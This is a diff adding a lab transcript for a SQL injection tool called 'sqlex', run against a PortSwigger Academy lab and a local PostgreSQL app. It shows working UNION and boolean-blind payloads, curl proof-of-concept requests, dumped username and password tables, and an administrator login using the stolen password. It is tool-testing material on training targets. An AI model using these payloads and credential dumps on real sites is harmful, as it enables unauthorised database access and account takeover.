@@ -1,0 +1,154 @@
+# LAB-24 transcript — PortSwigger Academy "UNION attack: retrieving multiple
+# values in a single column". Same goal as LAB-23 -- every username and password
+# out of a separate `users` table -- but only ONE of the query's two columns
+# accepts a string, so both values have to come back through it.
+#
+# All three runs are the same build. RUN 1 is the one that retrieved the
+# credentials; the instance read "Not solved" before it and was solved by the
+# login that followed. No code changed for this lab.
+
+# ---------------------------------------------------------------------------
+# RUN 1 — cold. Note col 1 is refused outright (HTTP 500) and col 2 is the only
+# usable slot, so the concatenation --union-dump already builds is not an
+# optimisation here, it is the only shape that works.
+$ sqlex -u https://0a1500f30382c284808894ee00c10086.web-security-academy.net/filter?category=Gifts -b --flush-session -t B --threads 8 -v 2 --union-dump -T users -C 'username,password'
+
+[INFO] testing 'GET' parameter 'category'
+[SUCCESS] 'category' is vulnerable
+  Backend  : PostgreSQL
+  Technique: boolean-based blind
+  Title    : AND boolean-based blind - WHERE or HAVING clause
+  Payload  : ' AND 02699=2699-- wXyW
+  Evidence : true/false pair differentiated by Page Ratio; 5 independent arithmetic conditions reproduced the split
+
+[POC] curl -sS -k -i 'https://0a1500f30382c284808894ee00c10086.web-security-academy.net/filter?category=Gifts%27%20AND%2002699%3D2699--%20wXyW'
+
+  [PROBE] ' UNION SELECT NULL-- wXyW                     HTTP 500   2519 bytes  rejected (HTTP 500)
+  [PROBE] ' UNION SELECT NULL,NULL-- wXyW                HTTP 200   4993 bytes  accepted
+  [PROBE] ' ORDER BY 1-- wXyW                            HTTP 200   4922 bytes  accepted
+  [PROBE] ' ORDER BY 2-- wXyW                            HTTP 200   4922 bytes  accepted
+  [PROBE] ' ORDER BY 3-- wXyW                            HTTP 500   2519 bytes  rejected (HTTP 500)
+[INFO] query returns 2 columns
+[INFO] confirmed by both ramps: UNION SELECT padding = 2, highest in-range ORDER BY ordinal = 2
+[INFO] union payload: ' UNION SELECT NULL,NULL-- wXyW
+  [PROBE] col 1  ' UNION SELECT 'EMzJIf',NULL-- wXyW                  HTTP 500   2519 bytes  rejected (HTTP 500)
+  [PROBE] col 2  ' UNION SELECT NULL,'EMzJIf'-- wXyW                  HTTP 200   5051 bytes  visible
+[INFO] column 2 carries string data (value 'EMzJIf' rendered in the response)
+[INFO] union payload: ' UNION SELECT NULL,'EMzJIf'-- wXyW
+[INFO] union payload: ' UNION SELECT NULL,'dHuazq'||COALESCE(CAST(username AS TEXT),'')||'GfcotQ'||COALESCE(CAST(password AS TEXT),'')||'dHuazq' FROM users-- wXyW
+
+[INFO] dumping table 'users' (3 rows)
+
++---------------+----------------------+
+| username      | password             |
++---------------+----------------------+
+| administrator | 447k3ad1oi0dhkm8g4k1 |
+| wiener        | n4v48duv1cswm4kxfdnv |
+| carlos        | qgal7feakvtvmx3o4afp |
++---------------+----------------------+
+[INFO] 3 rows read through column 2 in a single request
+[INFO] data saved to CSV under session directory
+
+[STATS] 33 requests in 19.3s
+
+# ---------------------------------------------------------------------------
+# Solving the lab: log in with what came back.
+$ CSRF=$(curl -s -c c.txt "$B/login" | grep -oP 'name="csrf" value="\K[^"]+')
+$ curl -s -b c.txt -c c.txt -d "csrf=$CSRF&username=administrator&password=447k3ad1oi0dhkm8g4k1" "$B/login" -o /dev/null -w '%{http_code}\n'
+302
+$ curl -s -b c.txt "$B/my-account" | grep -o 'Your username is: administrator'
+Your username is: administrator
+$ curl -s "$B/" | grep -oE 'is-solved|Congratulations[^<]*'
+Congratulations, you solved the lab!
+is-solved
+
+# ---------------------------------------------------------------------------
+# RUN 2 — warm session, with --report. Also the check on the two report fixes:
+# the evidence line is the one recorded at detection time (not "resumed from
+# session"), and "Source" says where the finding came from on the console only.
+$ sqlex -u https://0a1500f30382c284808894ee00c10086.web-security-academy.net/filter?category=Gifts -b --threads 8 --union-dump -T users -C 'username,password' --report l24-report.md
+
+[INFO] testing 'GET' parameter 'category'
+[SUCCESS] 'category' is vulnerable
+  Backend  : PostgreSQL
+  Technique: boolean-based blind
+  Title    : AND boolean-based blind - WHERE or HAVING clause
+  Payload  : ' AND 02699=2699-- wXyW
+  Evidence : true/false pair differentiated by Page Ratio; 5 independent arithmetic conditions reproduced the split
+  Source   : replayed from session file (no re-detection)
+
+[POC] curl -sS -k -i 'https://0a1500f30382c284808894ee00c10086.web-security-academy.net/filter?category=Gifts%27%20AND%2002699%3D2699--%20wXyW'
+
+[INFO] markdown report written to /tmp/claude-1000/-mnt-Data-0x00--OnGoingJobs--0x000--Jobs--0x01---Freelancing---0x009---hacking-tools---sqlex/7f514702-80a0-4ea6-bd6b-e3ae7ce4329f/scratchpad/l24-report.md
+[INFO] query returns 2 columns
+[INFO] confirmed by both ramps: UNION SELECT padding = 2, highest in-range ORDER BY ordinal = 2
+[INFO] union payload: ' UNION SELECT NULL,NULL-- wXyW
+[INFO] column 2 carries string data (value 'oNklVg' rendered in the response)
+[INFO] union payload: ' UNION SELECT NULL,'oNklVg'-- wXyW
+[INFO] union payload: ' UNION SELECT NULL,'SiHOzt'||COALESCE(CAST(username AS TEXT),'')||'ITVZPe'||COALESCE(CAST(password AS TEXT),'')||'SiHOzt' FROM users-- wXyW
+
+[INFO] dumping table 'users' (3 rows)
+
++---------------+----------------------+
+| username      | password             |
++---------------+----------------------+
+| wiener        | n4v48duv1cswm4kxfdnv |
+| administrator | 447k3ad1oi0dhkm8g4k1 |
+| carlos        | qgal7feakvtvmx3o4afp |
++---------------+----------------------+
+[INFO] 3 rows read through column 2 in a single request
+[INFO] data saved to CSV under session directory
+
+[STATS] 13 requests in 8.1s
+
+# ---------------------------------------------------------------------------
+# RUN 3 — the local PostgreSQL lab, whose users table this repository controls.
+# Query: SELECT id,name,category,price FROM products WHERE id = <inj> AND released=true
+# PostgreSQL refuses a string in id (1) and price (4); name (2) and category (3)
+# take it. This app swallows its errors, so the refusals show up as 'false page'
+# rather than as a status code -- the same conclusion reached a different way.
+$ sqlex -u http://127.0.0.1:8000/pg/product?id=1 -t B -b --flush-session --union-dump --suffix '-- ' -T users -C 'username,password' -v 2
+
+[INFO] testing 'GET' parameter 'id'
+[SUCCESS] 'id' is vulnerable
+  Backend  : PostgreSQL
+  Technique: boolean-based blind
+  Title    : Boolean-based blind - Parameter replace (original value)
+  Payload  : (SELECT (CASE WHEN (07823=7823) THEN 1 ELSE (SELECT 09567 UNION SELECT 08652) END))-- 
+  Evidence : true/false pair differentiated by Content Length, Page Ratio; 5 independent arithmetic conditions reproduced the split
+
+[POC] curl -sS -k -i 'http://127.0.0.1:8000/pg/product?id=%28SELECT%20%28CASE%20WHEN%20%2807823%3D7823%29%20THEN%201%20ELSE%20%28SELECT%2009567%20UNION%20SELECT%2008652%29%20END%29%29--%20'
+
+  [PROBE]  UNION SELECT NULL--                           HTTP 200    181 bytes  rejected (false page)
+  [PROBE]  UNION SELECT NULL,NULL--                      HTTP 200    181 bytes  rejected (false page)
+  [PROBE]  UNION SELECT NULL,NULL,NULL--                 HTTP 200    181 bytes  rejected (false page)
+  [PROBE]  UNION SELECT NULL,NULL,NULL,NULL--            HTTP 200    248 bytes  accepted
+  [PROBE]  ORDER BY 1--                                  HTTP 200    208 bytes  accepted
+  [PROBE]  ORDER BY 2--                                  HTTP 200    208 bytes  accepted
+  [PROBE]  ORDER BY 3--                                  HTTP 200    208 bytes  accepted
+  [PROBE]  ORDER BY 4--                                  HTTP 200    208 bytes  accepted
+  [PROBE]  ORDER BY 5--                                  HTTP 200    181 bytes  rejected (false page)
+[INFO] query returns 4 columns
+[INFO] confirmed by both ramps: UNION SELECT padding = 4, highest in-range ORDER BY ordinal = 4
+[INFO] union payload:  UNION SELECT NULL,NULL,NULL,NULL-- 
+  [PROBE] col 1   UNION SELECT 'rxnWKW',NULL,NULL,NULL--              HTTP 200    181 bytes  rejected (false page)
+  [PROBE] col 2   UNION SELECT NULL,'rxnWKW',NULL,NULL--              HTTP 200    250 bytes  visible
+  [PROBE] col 3   UNION SELECT NULL,NULL,'rxnWKW',NULL--              HTTP 200    250 bytes  visible
+  [PROBE] col 4   UNION SELECT NULL,NULL,NULL,'rxnWKW'--              HTTP 200    181 bytes  rejected (false page)
+[INFO] columns 2, 3 carry string data (value 'rxnWKW' rendered in the response)
+[INFO] union payload:  UNION SELECT NULL,'rxnWKW',NULL,NULL-- 
+[INFO] union payload:  UNION SELECT NULL,'ddGBME'||COALESCE(CAST(username AS TEXT),'')||'mYxmFz'||COALESCE(CAST(password AS TEXT),'')||'ddGBME',NULL,NULL FROM users-- 
+
+[INFO] dumping table 'users' (3 rows)
+
++---------------+--------------+
+| username      | password     |
++---------------+--------------+
+| administrator | pg_adm1n_k3y |
+| carlos        | montoya      |
+| wiener        | peter        |
++---------------+--------------+
+[INFO] 3 rows read through column 2 in a single request
+[INFO] data saved to CSV under session directory
+
+[STATS] 43 requests in 0.8s
